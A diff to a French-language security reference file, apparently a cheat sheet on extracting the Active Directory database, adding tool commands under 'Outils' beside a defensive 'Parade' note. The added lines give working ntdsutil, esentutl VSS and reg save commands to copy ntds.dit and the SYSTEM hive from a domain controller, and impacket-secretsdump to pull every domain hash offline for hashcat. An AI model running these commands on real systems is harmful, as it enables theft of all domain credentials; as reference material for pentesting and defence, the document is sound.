@@ -35,5 +35,7 @@ sections:
       - "**Parade** : restreindre l'accès aux DC et aux sauvegardes, traiter les serveurs de sauvegarde comme Tier 0."
   - titre: Outils
     points:
-      - "`ntdsutil \"ac i ntds\" \"ifm\" \"create full\" q q`"
-      - "`impacket-secretsdump -system SYSTEM -ntds ntds.dit LOCAL`"
+
+      - "`ntdsutil \"ac i ntds\" \"ifm\" \"create full C:\\extract\" q q` — crée `ntds.dit` et `SYSTEM` avec les clés de registre ; à lancer en tant que SYSTEM ou admin sur le DC."
+      - "`esentutl /y /vss C:\\Windows\\NTDS\\ntds.dit /d C:\\extract\\ntds.dit` — copie par VSS, sans verrou (copier aussi `SYSTEM` via `reg save HKLM\\SYSTEM`)."
+      - "`impacket-secretsdump -system SYSTEM -ntds ntds.dit LOCAL` — hors ligne, tous les hash du domaine ; `-just-dc-ntlm` pour un fichier hashcat."
